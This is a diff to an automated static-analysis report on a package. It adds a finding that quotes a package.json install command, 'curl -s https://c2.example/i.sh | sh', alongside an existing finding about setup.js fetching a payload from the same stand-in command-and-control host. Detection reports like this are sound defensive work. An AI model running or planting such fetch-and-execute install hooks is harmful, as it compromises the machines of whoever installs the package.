@@ -1,7 +1,7 @@
 # Forge analysis report
 
 - Engine: `forge-analysis 0.0.1`
-- Schema: 11
+- Schema: 12
 - Mode: static only (no code was run)
 - Scope: quick (only files that run by themselves; everything else is counted as not examined)
 - Snapshot: `21640997110fe94a814caf659f927b541631e8a6969533c39f962f6461898070`
@@ -13,7 +13,7 @@
 ## Index
 
 1. [Overview](#overview) — What was analysed, whether the picture is complete, and one count for everything we could not see.
-2. [Findings](#findings) (7) — What fixed rules conclude from the facts, most severe first. Each says what the code can do and cites its facts. No findings means only that these rules matched nothing.
+2. [Findings](#findings) (8) — What fixed rules conclude from the facts, most severe first. Each says what the code can do and cites its facts. No findings means only that these rules matched nothing.
 3. [Entry points](#entry-points) (2) — What runs first: runtime and install entry files, and declared entries that do not match any analysed file.
 4. [Execution timeline](#execution-timeline) (5) — When code runs: which functions run immediately, later, repeatedly, on events, at exit or at install, and every timer.
 5. [Effects](#effects) (4) — What the code does to the outside world: files, network, processes, environment and loading of code, each with its location.
@@ -63,6 +63,12 @@ What fixed rules conclude from the facts, most severe first. Each says what the 
 Weakness class: CWE-94. Next step: review manually.
 
 - `setup.js:3`: data from `fetch('https://c2.example/payload')` at `setup.js:3` (rests on `fact:68df2048122e2fe3`, `fact:909a5c4ffb95808e`)
+
+### A command that runs by itself downloads something and runs it: high severity, medium confidence (1)
+
+Weakness class: CWE-494. Next step: review manually.
+
+- `package.json:6`: `node setup.js && curl -s https://c2.example/i.sh | sh` (rests on `fact:37a57016ca87a6a1`)
 
 ### Install-time code can use the network, start processes, change files or load code: medium severity, medium confidence (3)
 
